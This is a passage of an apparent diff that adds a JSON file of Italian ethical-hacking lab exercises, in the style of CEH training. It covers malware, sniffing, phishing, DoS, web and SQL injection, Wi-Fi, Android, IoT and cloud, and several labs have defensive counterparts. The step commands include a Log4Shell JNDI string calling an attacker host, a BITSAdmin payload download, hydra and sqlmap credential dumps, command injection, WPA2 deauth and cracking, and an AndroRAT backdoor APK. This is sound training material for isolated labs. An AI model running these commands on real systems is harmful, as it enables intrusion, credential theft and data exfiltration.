+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Configura i payload (disabilita task manager, ecc.).",
+    "cmd": "",
+    "out": "virus.exe creato"
+   },
+   {
+    "t": "Esegui nella VM e osserva.",
+    "cmd": "",
+    "out": "Effetti sul sistema; ripristina lo snapshot dopo"
+   }
+  ]
+ },
+ {
+  "id": 34,
+  "mod": "Malware Threats",
+  "title": "Lab 3 — Analisi malware (sandbox/DIE/IDA)",
+  "obj": "Analisi statica e disassembly.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Hybrid Analysis",
+   "Detect It Easy",
+   "IDA",
+   "OllyDbg"
+  ],
+  "target": "campione di malware di test",
+  "setup": "Sandbox online + VM di analisi isolata. Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: scan su Hybrid Analysis.",
+    "cmd": "",
+    "out": "verdetto, IOC, comportamenti di rete"
+   },
+   {
+    "t": "Task2: identifica il file con DIE.",
+    "cmd": "",
+    "out": "ELF x64, packer UPX rilevato"
+   },
+   {
+    "t": "Task3: disassembly con IDA/OllyDbg.",
+    "cmd": "",
+    "out": "funzioni, stringhe, chiamate API sospette"
+   }
+  ]
+ },
+ {
+  "id": 35,
+  "mod": "Malware Threats",
+  "title": "Lab 4 — Port & process monitoring",
+  "obj": "Rilevare attività malevola locale.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "TCPView",
+   "CurrPorts",
+   "Process Monitor"
+  ],
+  "target": "host Windows del lab",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: connessioni/porte con TCPView/CurrPorts.",
+    "cmd": "",
+    "out": "processo sconosciuto in LISTEN su 4444"
+   },
+   {
+    "t": "Task2: attività processi con Process Monitor.",
+    "cmd": "",
+    "out": "scritture su Run key, file temporanei sospetti"
+   }
+  ]
+ },
+ {
+  "id": 36,
+  "mod": "Sniffing",
+  "title": "Lab 1 — MAC flooding & DHCP starvation",
+  "obj": "Attacchi di layer 2.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "macof",
+   "yersinia"
+  ],
+  "target": "rete cehlab (eth0 del Kali)",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "MAC flooding della rete (riempie la CAM table).",
+    "cmd": "macof -i eth0 -n 500",
+    "out": "500 frame con MAC/IP casuali inviati sulla rete"
+   },
+   {
+    "t": "DHCP starvation: richiede lease con MAC falsi.",
+    "cmd": "timeout 8 yersinia dhcp -attack 1 -interface eth0",
+    "out": "DISCOVER inviati (in docker non c'e' un DHCP: dimostra il tool)"
+   }
+  ]
+ },
+ {
+  "id": 37,
+  "mod": "Sniffing",
+  "title": "Lab 2 — Password sniffing (tcpdump)",
+  "obj": "Catturare credenziali in chiaro.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "tcpdump"
+  ],
+  "target": "metasploitable (FTP in chiaro)",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Avvia la cattura sul traffico FTP (porta 21).",
+    "cmd": "tcpdump -i eth0 -A -l port 21 > /tmp/cap.txt &",
+    "out": "cattura avviata su eth0"
+   },
+   {
+    "t": "Genera un login FTP (vittima simulata).",
+    "cmd": "curl -s ftp://metasploitable --user msfadmin:msfadmin -o /dev/null",
+    "out": "login FTP eseguito"
+   },
+   {
+    "t": "Estrai le credenziali catturate in chiaro.",
+    "cmd": "grep -aE 'USER|PASS' /tmp/cap.txt",
+    "out": "USER msfadmin / PASS msfadmin"
+   }
+  ]
+ },
+ {
+  "id": 38,
+  "mod": "Sniffing",
+  "title": "Lab 3 — Detect ARP poisoning & promiscuous",
+  "obj": "Rilevare lo sniffing in rete.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "nmap",
+   "arp"
+  ],
+  "target": "rete cehlab",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable",
+   "dvwa"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Rileva host in modalita promiscua.",
+    "cmd": "nmap --script sniffer-detect metasploitable dvwa",
+    "out": "report sniffer-detect per host"
+   },
+   {
+    "t": "(Difesa) controlla la tabella ARP per MAC duplicati.",
+    "cmd": "arp -a",
+    "out": "stesso IP con 2 MAC = segnale di ARP poisoning"
+   }
+  ]
+ },
+ {
+  "id": 39,
+  "mod": "Social Engineering",
+  "title": "Lab 1 — Credential harvest (SET)",
+  "obj": "Clonare una pagina di login e catturare credenziali.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "SET"
+  ],
+  "target": "vittima del lab",
+  "setup": "Kali su rete di lab (vittima consenziente). Dalla shell del Kali del lab (.\\lab.ps1 attack) verso un dominio/target TUO o di test. Vedi Setup Lab.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Avvia SET e scegli Credential Harvester.",
+    "cmd": "setoolkit",
+    "out": "1) Social-Engineering Attacks"
+   },
+   {
+    "t": "Clona il sito e attendi l'input.",
+    "cmd": "",
+    "out": "credenziali inserite dalla vittima catturate"
+   }
+  ]
+ },
+ {
+  "id": 40,
+  "mod": "Social Engineering",
+  "title": "Lab 2 — Detect phishing (Netcraft)",
+  "obj": "Riconoscere siti di phishing.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Netcraft"
+  ],
+  "target": "URL sospetto",
+  "setup": "Estensione/servizio Netcraft online.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Controlla l'URL su Netcraft.",
+    "cmd": "",
+    "out": "Rischio phishing, eta dominio, hosting sospetto"
+   }
+  ]
+ },
+ {
+  "id": 41,
+  "mod": "Social Engineering",
+  "title": "Lab 3 — Phishing email con ChatGPT (AI)",
+  "obj": "Capire come l'AI genera email di phishing (test autorizzato).",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "ChatGPT"
+  ],
+  "target": "test autorizzato",
+  "setup": "Solo entro un incarico autorizzato e nello scope. Scopo didattico/difensivo.",
+  "ai": true,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Analizza i tratti di un'email di phishing generata.",
+    "cmd": "",
+    "out": "urgenza, spoofing mittente, link mascherato"
+   },
+   {
+    "t": "Usa gli indicatori per la DIFESA.",
+    "cmd": "",
+    "out": "Costruisci filtri/awareness: riconoscere i pattern."
+   }
+  ]
+ },
+ {
+  "id": 42,
+  "mod": "Denial-of-Service",
+  "title": "Lab 1 — DDoS (UltraDDOS / botnet)",
+  "obj": "Osservare un attacco volumetrico in lab.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "UltraDDOS-v2",
+   "HOIC"
+  ],
+  "target": "server di lab tuo",
+  "setup": "SOLO rete di lab isolata contro un TUO target. Mai verso Internet. Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: flood con ISB/UltraDDOS.",
+    "cmd": "",
+    "out": "target satura CPU/banda, servizio degrada"
+   },
+   {
+    "t": "Task2: DDoS da botnet simulata.",
+    "cmd": "",
+    "out": "traffico da più bot verso la vittima"
+   }
+  ]
+ },
+ {
+  "id": 43,
+  "mod": "Denial-of-Service",
+  "title": "Lab 2 — Detect & protect (Anti DDoS Guardian)",
+  "obj": "Rilevare e mitigare un DDoS.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Anti DDoS Guardian"
+  ],
+  "target": "server di lab tuo",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Imposta limiti di connessione per IP.",
+    "cmd": "",
+    "out": "IP aggressivi limitati/bloccati"
+   },
+   {
+    "t": "Osserva la mitigazione durante il flood.",
+    "cmd": "",
+    "out": "connessioni anomale tagliate"
+   }
+  ]
+ },
+ {
+  "id": 44,
+  "mod": "Session Hijacking",
+  "title": "Lab 1 — Hijack (Caido) & intercept (Hetty)",
+  "obj": "Intercettare e manipolare sessioni HTTP.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Caido",
+   "Hetty"
+  ],
+  "target": "http://dvwa",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "dvwa"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: intercetta il traffico col proxy.",
+    "cmd": "",
+    "out": "richieste/risposte con cookie di sessione"
+   },
+   {
+    "t": "Task2: cattura e riusa il cookie di sessione.",
+    "cmd": "",
+    "out": "sessione della vittima impersonata"
+   }
+  ]
+ },
+ {
+  "id": 45,
+  "mod": "Session Hijacking",
+  "title": "Lab 2 — Detect hijacking (Wireshark)",
+  "obj": "Riconoscere segnali di hijacking.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Wireshark"
+  ],
+  "target": "pcap / rete cehlab",
+  "setup": "Analisi di un pcap o rete di lab.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Cerca reset TCP e sequenze anomale.",
+    "cmd": "tcp.flags.reset==1",
+    "out": "RST inattesi, desync delle sequenze"
+   },
+   {
+    "t": "Individua cookie riusati da IP diversi.",
+    "cmd": "",
+    "out": "stesso session id da due sorgenti"
+   }
+  ]
+ },
+ {
+  "id": 46,
+  "mod": "Evading IDS/Firewall/Honeypot",
+  "title": "Lab 1 — IDS Snort & honeypot Cowrie",
+  "obj": "Rilevare intrusioni e attirare attaccanti.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Snort",
+   "Cowrie"
+  ],
+  "target": "cowrie (honeypot) + Kali (Snort)",
+  "setup": ".\\lab.ps1 full    (avvia anche SNMP, DNS/AXFR, Log4Shell, OpenVAS)\n.\\lab.ps1 attack  (shell nel Kali)",
+  "ai": false,
+  "services": [
+   "cowrie"
+  ],
+  "profiles": [
+   "full"
+  ],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: Snort in ascolto che rileva uno scan.",
+    "cmd": "snort -A console -q -i eth0 2>/dev/null & sleep 1; nmap -sS cowrie; sleep 1",
+    "out": "Snort registra ALERT sul traffico di scan"
+   },
+   {
+    "t": "Task2: l'honeypot Cowrie cattura i tentativi SSH.",
+    "cmd": "ssh -o StrictHostKeyChecking=no -p 2222 root@cowrie",
+    "out": "finta shell: Cowrie registra credenziali e comandi (password: qualsiasi)"
+   }
+  ]
+ },
+ {
+  "id": 47,
+  "mod": "Evading IDS/Firewall/Honeypot",
+  "title": "Lab 2 — Firewall evasion (BITSAdmin)",
+  "obj": "Scaricare un file eludendo il firewall.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "BITSAdmin"
+  ],
+  "target": "host Windows del lab",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Scarica via servizio BITS fidato.",
+    "cmd": "bitsadmin /transfer job http://10.10.10.9/p.exe C:\\p.exe",
+    "out": "download come attività di sistema (meno sospetto)"
+   }
+  ]
+ },
+ {
+  "id": 48,
+  "mod": "Hacking Web Servers",
+  "title": "Lab 1 — Footprint web server (Netcraft/Telnet/NSE)",
+  "obj": "Raccogliere informazioni sul web server.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Netcraft",
+   "Telnet",
+   "Nmap NSE"
+  ],
+  "target": "metasploitable / Netcraft online",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: banner grabbing con Telnet.",
+    "cmd": "telnet metasploitable 80",
+    "out": "Server: Apache/2.2.8 (Ubuntu)"
+   },
+   {
+    "t": "Task2: info con NSE.",
+    "cmd": "nmap -p80 --script http-headers,http-enum metasploitable",
+    "out": "header Server, /phpinfo.php, /admin"
+   }
+  ]
+ },
+ {
+  "id": 49,
+  "mod": "Hacking Web Servers",
+  "title": "Lab 2 — FTP dictionary & Log4j RCE",
+  "obj": "Compromettere il web server.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Hydra",
+   "curl",
+   "netcat"
+  ],
+  "target": "metasploitable (FTP) / log4shell:8080",
+  "setup": ".\\lab.ps1 full    (avvia anche SNMP, DNS/AXFR, Log4Shell, OpenVAS)\n.\\lab.ps1 attack  (shell nel Kali)",
+  "ai": false,
+  "services": [
+   "metasploitable",
+   "log4shell"
+  ],
+  "profiles": [
+   "full"
+  ],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: dictionary attack FTP.",
+    "cmd": "hydra -l msfadmin -P /usr/share/wordlists/rockyou.txt ftp://metasploitable",
+    "out": "login: msfadmin password: msfadmin"
+   },
+   {
+    "t": "Task2: avvia un listener per il callback JNDI.",
+    "cmd": "nc -lvnp 1389 &",
+    "out": "in ascolto su 1389"
+   },
+   {
+    "t": "Invia la stringa Log4Shell in un header (CVE-2021-44228).",
+    "cmd": "curl http://log4shell:8080 -H 'X-Api-Version: ${jndi:ldap://attacker:1389/a}'",
+    "out": "il server vulnerabile si connette ad attacker:1389 -> vulnerabilità confermata"
+   }
+  ]
+ },
+ {
+  "id": 50,
+  "mod": "Hacking Web Servers",
+  "title": "Lab 3 — Web server attacks con ShellGPT (AI)",
+  "obj": "Generare e validare comandi di attacco web server.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "ShellGPT"
+  ],
+  "target": "metasploitable",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": true,
+  "services": [
+   "metasploitable"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Chiedi comando di enum web server.",
+    "cmd": "sgpt \"nmap http enumeration scripts for metasploitable\"",
+    "out": "nmap --script http-enum ..."
+   },
+   {
+    "t": "Esegui dopo verifica.",
+    "cmd": "nmap -p80 --script http-enum metasploitable",
+    "out": "path trovati"
+   }
+  ]
+ },
+ {
+  "id": 51,
+  "mod": "Hacking Web Applications",
+  "title": "Lab 1 — Recon + ZAP spider + scan",
+  "obj": "Mappare e scansionare un'app web.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Nmap",
+   "OWASP ZAP",
+   "SmartScanner"
+  ],
+  "target": "http://juice:3000 (Juice Shop)",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable",
+   "juice"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: recon con Nmap/Telnet.",
+    "cmd": "nmap -p80,443 --script http-title metasploitable",
+    "out": "titolo e tecnologie"
+   },
+   {
+    "t": "Task2: spidering con OWASP ZAP.",
+    "cmd": "",
+    "out": "endpoint e parametri mappati"
+   },
+   {
+    "t": "Task3: scan con SmartScanner (Windows GUI).",
+    "cmd": "",
+    "out": "alert XSS/SQLi/CSRF"
+   }
+  ]
+ },
+ {
+  "id": 52,
+  "mod": "Hacking Web Applications",
+  "title": "Lab 2 — Brute-force (Burp) & RCE",
+  "obj": "Attaccare autenticazione ed eseguire codice.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "Burp Suite"
+  ],
+  "target": "http://dvwa",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "metasploitable",
+   "dvwa"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Task1: brute force del login con Intruder.",
+    "cmd": "",
+    "out": "password trovata dalla lunghezza risposta diversa"
+   },
+   {
+    "t": "Task2: Command Injection -> RCE.",
+    "cmd": "metasploitable; whoami",
+    "out": "www-data (comando OS eseguito)"
+   }
+  ]
+ },
+ {
+  "id": 53,
+  "mod": "Hacking Web Applications",
+  "title": "Lab 3 — Scan con N-Stalker",
+  "obj": "Scansione di sicurezza dell'app web.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "N-Stalker"
+  ],
+  "target": "app web del lab",
+  "setup": "Richiede una VM vera: usa Vagrant/VirtualBox o GOAD (vedi Setup Lab). Non riproducibile in container.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Avvia una scansione completa.",
+    "cmd": "",
+    "out": "report: XSS, header mancanti, file esposti"
+   }
+  ]
+ },
+ {
+  "id": 54,
+  "mod": "Hacking Web Applications",
+  "title": "Lab 4 — Web app hacking con ShellGPT (AI)",
+  "obj": "Payload e comandi web generati dall'AI.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "ShellGPT"
+  ],
+  "target": "http://dvwa",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": true,
+  "services": [
+   "dvwa"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Chiedi payload di test XSS.",
+    "cmd": "sgpt \"basic reflected XSS test payloads\"",
+    "out": "<script>alert(1)</script> ..."
+   },
+   {
+    "t": "Prova nello scope autorizzato.",
+    "cmd": "",
+    "out": "verifica il contesto prima di usarli"
+   }
+  ]
+ },
+ {
+  "id": 55,
+  "mod": "SQL Injection",
+  "title": "Lab 1 — SQLi con sqlmap",
+  "obj": "Estrarre database via SQL injection.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "sqlmap"
+  ],
+  "target": "http://mutillidae",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "mutillidae"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Rileva l'iniezione.",
+    "cmd": "sqlmap -u \"http://mutillidae/index.php?page=user-info.php&username=1&password=1&user-info-php-submit-button=View\" --batch",
+    "out": "parameter 'username' is injectable"
+   },
+   {
+    "t": "Enumera i database.",
+    "cmd": "sqlmap -u \"http://mutillidae/index.php?page=user-info.php&username=1\" --batch --dbs",
+    "out": "information_schema, nowasp"
+   },
+   {
+    "t": "Dump della tabella accounts.",
+    "cmd": "sqlmap -u \"http://mutillidae/index.php?page=user-info.php&username=1\" --batch -D nowasp -T accounts --dump",
+    "out": "admin | adminpass"
+   }
+  ]
+ },
+ {
+  "id": 56,
+  "mod": "SQL Injection",
+  "title": "Lab 2 — Detect SQLi con OWASP ZAP",
+  "obj": "Scoprire SQLi con scanner passivo/attivo.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "OWASP ZAP"
+  ],
+  "target": "http://mutillidae",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": false,
+  "services": [
+   "mutillidae"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Spider + Active Scan.",
+    "cmd": "",
+    "out": "Alert: SQL Injection su parametro username"
+   }
+  ]
+ },
+ {
+  "id": 57,
+  "mod": "SQL Injection",
+  "title": "Lab 3 — SQLi con ShellGPT (AI)",
+  "obj": "Payload SQLi generati e validati con l'AI.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "ShellGPT"
+  ],
+  "target": "http://mutillidae",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)",
+  "ai": true,
+  "services": [
+   "mutillidae"
+  ],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Chiedi payload di bypass auth.",
+    "cmd": "sgpt \"sql injection auth bypass payloads\"",
+    "out": "' OR '1'='1' -- ..."
+   },
+   {
+    "t": "Prova nello scope e verifica.",
+    "cmd": "",
+    "out": "conferma manualmente il comportamento"
+   }
+  ]
+ },
+ {
+  "id": 58,
+  "mod": "Hacking Wireless",
+  "title": "Lab 1 — WPA2 cracking (Aircrack-ng)",
+  "obj": "Recuperare la PSK WPA2 dall'handshake.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "aircrack-ng",
+   "airodump-ng",
+   "aireplay-ng"
+  ],
+  "target": "il TUO AP di test",
+  "setup": "HARDWARE: adattatore Wi-Fi USB monitor+injection è un TUO AP di test. Non virtualizzabile.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Monitor mode.",
+    "cmd": "airmon-ng start wlan0",
+    "out": "wlan0mon up"
+   },
+   {
+    "t": "Trova AP e canale.",
+    "cmd": "airodump-ng wlan0mon",
+    "out": "BSSID AA:BB:CC CH6 WPA2 TargetNet"
+   },
+   {
+    "t": "Cattura handshake.",
+    "cmd": "airodump-ng -c 6 --bssid AA:BB:CC -w cap wlan0mon",
+    "out": "attesa handshake"
+   },
+   {
+    "t": "Deauth.",
+    "cmd": "aireplay-ng --deauth 5 -a AA:BB:CC wlan0mon",
+    "out": "WPA handshake captured"
+   },
+   {
+    "t": "Crack offline.",
+    "cmd": "aircrack-ng cap-01.cap -w rockyou.txt",
+    "out": "KEY FOUND! [ MyWifiPass2024 ]"
+   }
+  ]
+ },
+ {
+  "id": 59,
+  "mod": "Hacking Mobile",
+  "title": "Lab 1 — Android via ADB (PhoneSploit-Pro)",
+  "obj": "Sfruttare ADB esposto.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "PhoneSploit-Pro",
+   "adb"
+  ],
+  "target": "AVD di test (porta 5555)",
+  "setup": "Emulatore Android (Android Studio AVD) con ADB TCP. Vedi Setup Lab.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "https://developer.android.com/studio",
+  "steps": [
+   {
+    "t": "Connetti via ADB TCP.",
+    "cmd": "adb connect 10.10.10.20:5555",
+    "out": "connected to 10.10.10.20:5555"
+   },
+   {
+    "t": "Shell e dump dati.",
+    "cmd": "adb shell; pull /sdcard/DCIM",
+    "out": "shell ottenuta, file estratti"
+   }
+  ]
+ },
+ {
+  "id": 60,
+  "mod": "Hacking Mobile",
+  "title": "Lab 2 — APK backdoor (AndroRAT)",
+  "obj": "Creare un APK malevolo (lab isolato).",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "AndroRAT"
+  ],
+  "target": "AVD di test",
+  "setup": "Emulatore isolato. Scopo didattico.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "https://developer.android.com/studio",
+  "steps": [
+   {
+    "t": "Genera l'APK trojanizzato.",
+    "cmd": "java -jar androrat.jar",
+    "out": "backdoor.apk (host, porta)"
+   },
+   {
+    "t": "Installa nell'emulatore e prendi controllo.",
+    "cmd": "adb install backdoor.apk",
+    "out": "sessione RAT: contatti, SMS, posizione"
+   }
+  ]
+ },
+ {
+  "id": 61,
+  "mod": "Hacking Mobile",
+  "title": "Lab 3 — Secure Android (AVG)",
+  "obj": "Difesa: rilevare app malevole.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "AVG"
+  ],
+  "target": "AVD di test",
+  "setup": "Emulatore o dispositivo di test.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "https://developer.android.com/studio",
+  "steps": [
+   {
+    "t": "Scansiona le app installate.",
+    "cmd": "",
+    "out": "AVG rileva backdoor.apk come malware e la rimuove"
+   }
+  ]
+ },
+ {
+  "id": 62,
+  "mod": "IoT and OT",
+  "title": "Lab 1 — IoT footprinting (Shodan)",
+  "obj": "Trovare dispositivi IoT/OT esposti.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Shodan"
+  ],
+  "target": "ricerche su dispositivi tuoi/di test",
+  "setup": "Servizio online shodan.io (account tuo).",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "https://www.shodan.io",
+  "steps": [
+   {
+    "t": "Cerca dispositivi per prodotto/porta.",
+    "cmd": "",
+    "out": "telecamere, PLC, router esposti (metadati)"
+   }
+  ]
+ },
+ {
+  "id": 63,
+  "mod": "IoT and OT",
+  "title": "Lab 2 — Analisi traffico IoT (Wireshark)",
+  "obj": "Analizzare il traffico di un dispositivo IoT.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "Wireshark"
+  ],
+  "target": "pcap IoT / rete cehlab",
+  "setup": "Pcap IoT di esempio o dispositivo su rete di lab.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Filtra MQTT/CoAP.",
+    "cmd": "mqtt || coap",
+    "out": "topic MQTT e payload in chiaro"
+   }
+  ]
+ },
+ {
+  "id": 64,
+  "mod": "IoT and OT",
+  "title": "Lab 3 — Replay attack sul CAN bus",
+  "obj": "Ritrasmettere frame CAN catturati.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "can-utils"
+  ],
+  "target": "vcan0 nel Kali",
+  "setup": ".\\lab.ps1 up      (avvia Kali + target)\n.\\lab.ps1 attack  (shell nel Kali: esegui qui i comandi)\nNB: richiede il modulo kernel vcan (su WSL2 potrebbe non essere disponibile).",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Crea e attiva una CAN virtuale.",
+    "cmd": "modprobe vcan 2>/dev/null; ip link add dev vcan0 type vcan; ip link set up vcan0",
+    "out": "vcan0 up (se il kernel ha vcan)"
+   },
+   {
+    "t": "Cattura e invia alcuni frame.",
+    "cmd": "candump -l vcan0 & sleep 1; cansend vcan0 123#DEADBEEF",
+    "out": "frame 123#DEADBEEF nel log candump-*.log"
+   },
+   {
+    "t": "Replay dei frame catturati.",
+    "cmd": "canplayer -I candump-*.log",
+    "out": "frame ritrasmessi -> azione ripetuta"
+   }
+  ]
+ },
+ {
+  "id": 65,
+  "mod": "Cloud Computing",
+  "title": "Lab 1 — Azure recon (AADInternals)",
+  "obj": "Ricognizione su Azure AD.",
+  "auto": false,
+  "manual": true,
+  "tools": [
+   "AADInternals"
+  ],
+  "target": "tuo tenant di test",
+  "setup": "Tenant Azure di TEST tuo (free). PowerShell.",
+  "ai": false,
+  "services": [],
+  "profiles": [],
+  "openUrl": "https://portal.azure.com",
+  "steps": [
+   {
+    "t": "Info sul tenant da un dominio.",
+    "cmd": "Get-AADIntTenantID -Domain contoso.com",
+    "out": "TenantID, brand, federazione"
+   },
+   {
+    "t": "Enumera informazioni pubbliche.",
+    "cmd": "Invoke-AADIntReconAsOutsider -DomainName contoso.com",
+    "out": "domini, MDI, DesktopSSO"
+   }
+  ]
+ },
+ {
+  "id": 66,
+  "mod": "Cloud Computing",
+  "title": "Lab 2 — S3 bucket esposto (AWS CLI)",
+  "obj": "Enumerare un bucket S3 mal configurato.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "AWS CLI"
+  ],
+  "target": "localstack (bucket target-backups)",
+  "setup": ".\\lab.ps1 cloud   (avvia LocalStack: finto AWS locale, gia' provisionato)\n.\\lab.ps1 attack  (shell nel Kali)",
+  "ai": false,
+  "services": [
+   "localstack"
+  ],
+  "profiles": [
+   "cloud"
+  ],
+  "openUrl": "",
+  "steps": [
+   {
+    "t": "Imposta credenziali fittizie (LocalStack accetta qualsiasi).",
+    "cmd": "export AWS_ACCESS_KEY_ID=test AWS_SECRET_ACCESS_KEY=test AWS_DEFAULT_REGION=us-east-1",
+    "out": "ambiente pronto"
+   },
+   {
+    "t": "Lista il bucket esposto.",
+    "cmd": "aws --endpoint-url=http://localstack:4566 s3 ls s3://target-backups",
+    "out": "employees.csv  db_backup.sql"
+   },
+   {
+    "t": "Scarica un file sensibile.",
+    "cmd": "aws --endpoint-url=http://localstack:4566 s3 cp s3://target-backups/employees.csv .",
+    "out": "download: employees.csv"
+   },
+   {
+    "t": "Difesa: blocca l'accesso pubblico.",
+    "cmd": "aws --endpoint-url=http://localstack:4566 s3api put-public-access-block --bucket target-backups --public-access-block-configuration BlockPublicAcls=true",
+    "out": "public access bloccato"
+   }
+  ]
+ },
+ {
+  "id": 67,
+  "mod": "Cloud Computing",
+  "title": "Lab 3 — IAM privilege escalation",
+  "obj": "Scalare privilegi via policy mal configurata.",
+  "auto": true,
+  "manual": false,
+  "tools": [
+   "AWS CLI"
+  ],
+  "target": "localstack (utente lowpriv)",
+  "setup": ".\\lab.ps1 cloud   (avvia LocalStack: finto AWS locale, gia' provisionato)\n.\\lab.ps1 attack  (shell nel Kali)",
+  "ai": false,
+  "services": [
